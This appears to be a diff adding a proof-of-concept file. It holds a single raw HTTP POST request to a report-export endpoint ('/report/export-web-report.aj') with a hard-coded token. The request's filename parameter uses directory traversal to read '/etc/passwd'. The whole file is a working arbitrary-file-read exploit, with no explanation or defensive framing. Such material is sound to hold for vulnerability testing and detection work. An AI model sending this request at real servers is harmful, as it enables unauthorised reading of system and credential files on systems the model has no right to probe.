@@ -1,0 +1,6 @@
+POST /report/export-web-report.aj HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+Token: 18249c5f2074ce8e1ce60e8ab9bc1e6916cb5d9ab7aec77958f685b156b07726
+
+filename=../../../../../../../../../../etc/passwd&name=test.txt
